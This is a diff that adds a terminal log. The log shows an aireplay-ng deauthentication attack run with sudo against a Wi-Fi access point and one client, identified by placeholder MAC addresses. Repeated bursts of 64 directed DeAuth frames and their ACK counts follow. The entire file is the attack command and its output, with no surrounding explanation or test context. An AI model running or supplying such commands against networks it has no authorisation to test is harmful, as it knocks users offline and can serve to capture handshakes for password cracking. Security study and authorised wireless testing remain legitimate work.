@@ -1,0 +1,7 @@
+❯ sudo aireplay-ng --deauth 5 -a AA:BB:CC:DD:EE:01 -c 11:22:33:44:55:01 wlp5s0mon
+15:41:55  Waiting for beacon frame (BSSID: AA:BB:CC:DD:EE:01) on channel 9
+15:41:56  Sending 64 directed DeAuth (code 7). STMAC: [11:22:33:44:55:01] [50|64 ACKs]
+15:41:56  Sending 64 directed DeAuth (code 7). STMAC: [11:22:33:44:55:01] [ 9|64 ACKs]
+15:41:57  Sending 64 directed DeAuth (code 7). STMAC: [11:22:33:44:55:01] [ 0|64 ACKs]
+15:41:57  Sending 64 directed DeAuth (code 7). STMAC: [11:22:33:44:55:01] [23|61 ACKs]
+15:41:58  Sending 64 directed DeAuth (code 7). STMAC: [11:22:33:44:55:01] [ 0|64 ACKs]
